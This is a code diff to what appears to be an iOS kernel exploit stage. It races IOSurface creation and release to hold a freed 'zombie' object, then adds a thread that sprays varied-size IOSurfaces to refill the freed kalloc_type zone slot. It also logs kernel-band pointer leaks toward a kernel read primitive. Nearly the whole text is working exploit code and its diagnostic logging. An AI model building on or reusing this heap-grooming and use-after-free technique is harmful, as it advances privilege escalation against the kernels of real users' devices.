@@ -57,7 +57,7 @@
 #import <time.h>
 #import <unistd.h>
 
-#define P198_BUILD   @"p198-fieldreflect-v2-keepcaptures"
+#define P198_BUILD   @"p198-fieldreflect-v3-samezone"
 #define P198_ATTEMPTS 3
 #define P198_SECONDS  10
 #define P198_RACERS    4
@@ -94,6 +94,24 @@ static p198_fileport_t p198_fileport;
 
 static CFDictionaryRef p198_surf_dict(void) {
     int32_t w = 64, h = 64, bpe = 4, bpr = w * 4, as = w * h * 4; /* 0x4000 */
+    const int32_t vv[5] = { w, h, bpe, bpr, as };
+    const void *keys[5] = { CFSTR("IOSurfaceWidth"), CFSTR("IOSurfaceHeight"),
+        CFSTR("IOSurfaceBytesPerElement"), CFSTR("IOSurfaceBytesPerRow"),
+        CFSTR("IOSurfaceAllocSize") };
+    CFNumberRef n[5];
+    for (int i = 0; i < 5; i++) n[i] = CFNumberCreate(NULL, kCFNumberSInt32Type, &vv[i]);
+    CFDictionaryRef d = CFDictionaryCreate(NULL, keys, (const void **)n, 5,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    for (int i = 0; i < 5; i++) CFRelease(n[i]);
+    return d;
+}
+
+/* v3: VARIED-dimension surface factory — a same-zone refill of the freed
+   inner struct is only VISIBLE if the refilling surface's dims differ
+   from the captured ones (v2 churned with identical 64x64 surfaces, so a
+   refill could never show as a field flip). */
+static CFDictionaryRef p198_surf_dict_wh(int32_t w, int32_t h) {
+    int32_t bpe = 4, bpr = w * 4, as = w * h * 4;
     const int32_t vv[5] = { w, h, bpe, bpr, as };
     const void *keys[5] = { CFSTR("IOSurfaceWidth"), CFSTR("IOSurfaceHeight"),
         CFSTR("IOSurfaceBytesPerElement"), CFSTR("IOSurfaceBytesPerRow"),
@@ -230,6 +248,41 @@ static void *p198_r2(void *u) {
     return NULL;
 }
 
+/* v3: the SAME-ZONE churn thread. The v2 device law (5 taps, 12 rounds
+   each, zero field flips): socket+fileport churn can NEVER refill an
+   IOSurface kalloc_type zone — the freed inner struct lives there, and
+   kalloc_type zones are type-isolated, so only NEW IOSURFACE OBJECTS can
+   re-take the slot. Azozz's recipe needed a same-zone sprayer for the
+   same reason. This thread keeps creating VARIED-dimension surfaces
+   during S2 so a refill is VISIBLE (dims flip on the held zombie); a
+   pointer-bearing refill shows as a kernel-band field (the kptr). */
+struct p198_churn_shared { atomic_bool stop; _Atomic uint64_t made; };
+static void *p198_r3(void *u) {
+    struct p198_churn_shared *cs = (struct p198_churn_shared *)u;
+    static const int32_t dims[][2] = {
+        {96,64},{64,96},{128,128},{160,96},{96,160},{192,64},{64,192},{64,64}
+    };
+    const int ND = (int)(sizeof dims / sizeof dims[0]);
+    int i = 0;
+    while (!atomic_load(&cs->stop)) {
+        CFDictionaryRef d = p198_surf_dict_wh(dims[i][0], dims[i][1]);
+        i = (i + 1) % ND;
+        void *v = p198_sfCreate(d);
+        if (d) CFRelease(d);
+        if (!v) { usleep(500); continue; }
+        void *b = p198_sfBase(v);
+        if (b) {
+            uint32_t sid = p198_sfGetID(v);
+            volatile uint64_t *w = (volatile uint64_t *)b;
+            uint64_t m = p198_magic(sid);
+            for (int k = 0; k < 8; k++) w[k] = m;
+        }
+        atomic_fetch_add(&cs->made, 1);
+        CFRelease(v);
+    }
+    return NULL;
+}
+
 @implementation P198ZombieFieldReflect
 
 + (NSString *)tap {
@@ -287,6 +340,24 @@ static void *p198_r2(void *u) {
         L(@"STOP: symbol resolution failed");
         if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
         return log;
+    }
+
+    /* v3 control: CopyValue on a KNOWN-HEALTHY surface. The v2 taps showed
+       CopyValue(zombie) = nil on every capture — without a control that
+       was uninterpretable (library quirk vs dead-object signal). */
+    if (p198_sfCopyVal) {
+        CFDictionaryRef hd = p198_surf_dict();
+        void *hv = p198_sfCreate(hd);
+        if (hd) CFRelease(hd);
+        if (hv) {
+            CFTypeRef v = p198_sfCopyVal(hv, CFSTR("IOSurfaceAllocSize"));
+            L([NSString stringWithFormat:@"CopyValue control (healthy surface) -> %@",
+               v ? ((__bridge NSString *)v) : @"(nil)"]);
+            if (v) CFRelease(v);
+            CFRelease(hv);
+        } else {
+            L(@"CopyValue control: healthy surface creation FAILED — control inconclusive");
+        }
     }
 
     /* ---- S1: capture + discriminate (p194's race, up to P198_ATTEMPTS) ---- */
@@ -410,9 +481,22 @@ static void *p198_r2(void *u) {
         return log;
     }
 
-    /* ---- S2: the reflection hunt across kernel churn ---- */
-    L([NSString stringWithFormat:@"--- S2: reflection hunt (sid=%u held; %d churn rounds) ---", zsid, P198_ROUNDS]);
-    int receipt = 0;
+    /* ---- S2: the reflection hunt — v3 runs BOTH churn classes ----
+       sockets+fileports (generic zones, the pixel channel) AND the r3
+       same-zone thread (varied-dim surface creation — the ONLY churn that
+       can refill the freed inner struct's kalloc_type zone, per the v2
+       device law of zero flips under socket-only churn). */
+    L([NSString stringWithFormat:@"--- S2: reflection hunt (sid=%u held; %d rounds; socks + same-zone surface churn) ---",
+       zsid, P198_ROUNDS]);
+    struct p198_churn_shared cs;
+    atomic_store(&cs.stop, false);
+    cs.made = 0;
+    pthread_t tch;
+    pthread_attr_t ca2;
+    pthread_attr_init(&ca2);
+    pthread_attr_set_qos_class_np(&ca2, QOS_CLASS_USER_INITIATED, 0);
+    pthread_create(&tch, &ca2, p198_r3, &cs);
+    int receipt = 0, refillReceipt = 0;
     for (int r = 0; r < P198_ROUNDS && !receipt; r++) {
         int sockOK = 0;
         for (int i = 0; i < P198_SOCKETS; i++) {
@@ -438,10 +522,19 @@ static void *p198_r2(void *u) {
             if (!firstQ) { firstQ = q; firstOff = off; }
             if (p198_band(q)) band++;
         }
-        L([NSString stringWithFormat:@"round %d: churn=%d socks; fields%@ pixelNZ=%d pixelBand=%d%@",
-           r, sockOK, changed ? @" CHANGED" : @" same", nz, band,
-           kptr ? [NSString stringWithFormat:@"  *** %@=0x%llx KERNEL-BAND ***", which ? which : "?",
-                      (unsigned long long)kv] : @""]);
+        /* v3: decode the pixel-magic identity — our captured sid's magic
+           (zombie leftover) vs another surface's magic (live tenant) vs
+           non-magic (foreign/kernel content). */
+        NSString *pixId;
+        if (!firstQ) pixId = @"all-zero";
+        else if (firstQ == p198_magic(zsid)) pixId = @"OUR-captured-magic (zombie leftover)";
+        else if ((firstQ >> 48) == 0xC198)
+            pixId = [NSString stringWithFormat:@"other-surface magic sid=%llu",
+                     (unsigned long long)(firstQ & 0xFFFFFFull)];
+        else pixId = [NSString stringWithFormat:@"non-magic 0x%016llx", (unsigned long long)firstQ];
+        L([NSString stringWithFormat:@"round %d: churn=%d socks +%llu surf; fields%@ pixelNZ=%d pixelBand=%d pixel[0]=%@",
+           r, sockOK, (unsigned long long)atomic_load(&cs.made),
+           changed ? @" CHANGED" : @" same", nz, band, pixId]);
         if (changed)
             L([p198_field_line("now", &now) stringByAppendingString:
                [NSString stringWithFormat:@"   (capture id=%u alloc=%zu w=%zu h=%zu bpr=%zu bpe=%zu)",
@@ -458,16 +551,22 @@ static void *p198_r2(void *u) {
             }
         } else if (band) {
             receipt = 1;
-            L([NSString stringWithFormat:@"=== RECEIPT: kernel-band qword in the pixel mapping at +0x%03zx "
+            L([NSString stringWithFormat:@"=== PIXEL-BAND RECEIPT: kernel-band qword in the pixel mapping at +0x%03zx "
                @"(0x%016llx) — the p194-class leak channel. NOT hasKread (kread32 gate).",
                firstOff, (unsigned long long)firstQ]);
+        } else if (changed) {
+            refillReceipt = 1;
+            L(@"=== REFILL RECEIPT: the held object's reflected fields CHANGED under same-zone surface churn — "
+              @"a NEW surface object re-took the freed inner-struct slot and our stale client mapping read it. "
+              @"The read-by-reuse channel is PROVEN (kread-class); a pointer-bearing refill is the kptr upgrade.");
         }
     }
-    if (!receipt)
-        L(@"no field flip and no kernel-band pixel content across all rounds — the captured "
-          @"object was likely a LIVE recycle (its kernel object never changed under churn). "
-          @"Honest negative; re-tap re-rolls. If flips appear but never kernel-band, the "
-          @"churn class needs tailoring to the inner-struct's zone.");
+    atomic_store(&cs.stop, true);
+    pthread_join(tch, NULL);
+    if (!receipt && !refillReceipt)
+        L(@"no field flip and no kernel-band content across all rounds even with same-zone surface churn — "
+          @"the captured object was a LIVE recycle whose backing the kernel owns outright. Honest negative; "
+          @"re-tap re-rolls.");
 
     CFRelease(zombie);
     L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
